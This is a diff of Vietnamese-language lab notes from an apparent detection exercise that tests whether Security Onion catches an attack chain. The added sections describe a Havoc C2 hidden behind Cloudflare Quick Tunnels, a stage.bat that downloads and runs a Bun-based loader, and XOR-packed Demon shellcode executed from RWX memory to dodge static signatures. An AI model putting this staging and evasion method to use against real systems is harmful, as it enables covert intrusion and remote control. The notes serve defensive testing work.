@@ -34,8 +34,11 @@ Chứng minh Security Onion phát hiện và điều tra được một chuỗi 
 Ghi chú: WSL2 đi qua NAT của host → trên VMnet2 traffic của attacker/C2 xuất hiện với **source 192.168.100.1**
 (host adapter), không phải IP WSL. Kali **không dùng** (đã tắt).
 
-Điều kiện mạng đã đáp ứng: host adapter VMnet2 `192.168.100.1/24`, NIC VMnet2 của Windows tĩnh
-`192.168.100.130/24`; portproxy 443/8080 → WSL; firewall cho phép TCP 443, 8080 từ `192.168.100.0/24`.
+Điều kiện mạng: NIC VMnet2 của Windows tĩnh `192.168.100.130/24`, host adapter VMnet2 `192.168.100.1/24`.
+Có hai cách cho nạn nhân gọi được staging (8080) + C2 (443) trên WSL:
+(a) **portproxy** trên host (`192.168.100.1:443/8080 → 172.22.72.179`, firewall `S7 C2`) — dùng khi attacker ở
+trong lab; (b) **Cloudflare Quick Tunnel** (`cloudflared tunnel --url ...`) — hạ tầng "ra Internet", không cần
+portproxy, dùng cho bản chạy 02/01/2027 (xem §7).
 
 ## 3. Chuỗi tấn công (đã chạy)
 
@@ -102,7 +105,27 @@ event.module: endpoint and event.kind: alert
 | WSL2 | 172.22.72.179/20 (NAT) |
 | Deno (cũ) | `deno.exe` (signed); loader `scripts/deno_loader.js` — đã bỏ |
 | Bun | `bun.exe` v1.5.0 (162.563.160 B, Authenticode Codeblog CORP) tại `C:\Program Files\Bun\bun.exe`; loader `scripts/bun_loader.js` |
-| Staging | `/home/sup3rshy/s7stage/`: `bun.exe`, `bun_loader.js`, `run_bun.bat`, `stage.bat`, `demon.x64.bin`, `deno.exe`, `loader.js` (bản staging của `scripts/deno_loader.js`; khác chút: comment + chuỗi log RX→RWX), `serve.sh` (:8080) |
+| Staging | `/home/sup3rshy/s7stage/`: `bun.exe`, `bun_loader.js`, `run_bun.bat`, `stage.bat`, `demon.x64.bin` (+ `.xor`), `serve.sh` (:8080) |
+
+### Hạ tầng qua Cloudflare Quick Tunnel (bản chạy 02/01/2027)
+
+| Thành phần | Lệnh | URL |
+|---|---|---|
+| Staging (file server) | `cd ~/s7stage && python -m http.server 8080`; `cloudflared tunnel --url http://localhost:8080` | `https://<staging>.trycloudflare.com` |
+| C2 (Havoc) | `cloudflared tunnel --url https://172.22.72.179:443` | `https://<c2>.trycloudflare.com` |
+
+- Havoc listener: **Hosts = hostname của tunnel C2** (vd `i-mumbai-recommends.trycloudflare.com`), PortBind/PortConn
+  443; sinh lại Demon từ listener đó → `demon.x64.bin` → `xor_pack.py` ra `.xor` → chép vào `s7stage/`.
+- `scripts/stage.bat`: đầu file có **một biến duy nhất** `set "BASE=https://<staging>.trycloudflare.com"` — mỗi lần
+  tạo tunnel mới chỉ sửa dòng này. `stage.bat` tự detach (`--bg`), tải `bun.exe`/`bun_loader.js`/`run_bun.bat`
+  (có retry), rồi gọi `run_bun.bat` với URL `%BASE%/demon.x64.bin.xor`; `bun_loader.js` nhận URL shellcode qua
+  `process.argv[2]`.
+- Guard: nếu `bun.exe` đang chạy → thoát; lock `stage.lock` chống chạy chồng, lock quá 120s bị coi là stale và xoá.
+- Lock cũ từng làm mọi lần chạy sau im lặng thoát → "PoC không ổn định"; đã thêm phần xoá stale lock.
+- Không cần portproxy cho đường tunnel. **Lưu ý visibility:** traffic nạn nhân → Cloudflare đi theo default route
+  VMnet8 (NAT) nên **không qua `ens224` (VMnet2)** → cảm biến không thấy phần tải file + C2 qua tunnel; chỉ thấy
+  request HFS khai thác (nếu attacker gọi `192.168.100.130` qua VMnet2). Muốn SO thấy cả chuỗi thì dùng lại
+  portproxy (a) hoặc cho victim ra Internet qua VMnet2 (ICS/NAT trên host adapter).
 
 ## 8. BYOSI — Bun (bun:ffi) nạp Demon shellcode
 
@@ -118,6 +141,17 @@ sang **Bun** (bun.exe Authenticode: O=Codeblog CORP, DigiCert; repo không có r
 
 Bun FFI → `VirtualAllocExNuma` RWX → `memcpy` → gọi shellcode qua callback `EnumUILanguagesW`.
 Lưu ý: BYOSI tránh được nhóm rule theo tiến trình/chữ ký module, nhưng hành vi + memory signature vẫn bị Defend bắt.
+
+### XOR shellcode (30/12)
+
+- `scripts/xor_pack.py` XOR `demon.x64.bin` với key `S7K3y-2026` → `demon.x64.bin.xor` (101.375 B,
+  sha256 `1061de161b8220263696092dd7071385f5e04c7f1bd101bce9fa46c2f95acefa`).
+- `bun_loader.js` fetch `demon.x64.bin.xor`, XOR giải mã trong JS, `memcpy` vào vùng RWX, `shellcode.fill(0)`
+  để xoá plaintext khỏi heap JS, rồi gọi `EnumUILanguagesW`.
+- Mục đích: không còn bytes Demon plaintext trên HTTP/file (né chữ ký dạng tĩnh / `scan_context: file`).
+  **Không** né `Windows.Trojan.Generic` (memory_signature, 4-of-12 hằng số) vì sau giải mã vùng nhớ thi hành vẫn
+  chứa plaintext — memory scan vẫn có thể bắn.
+- Phải chạy staging `serve.sh` (8080) để phục vụ `.xor`.
 
 ### EDR thực tế trên host (27/12): 7 alert / 5 rule trong cửa sổ 12:20–12:55Z, cộng dòng Deno 11:28Z (7 alert, ngoài cửa sổ)
 
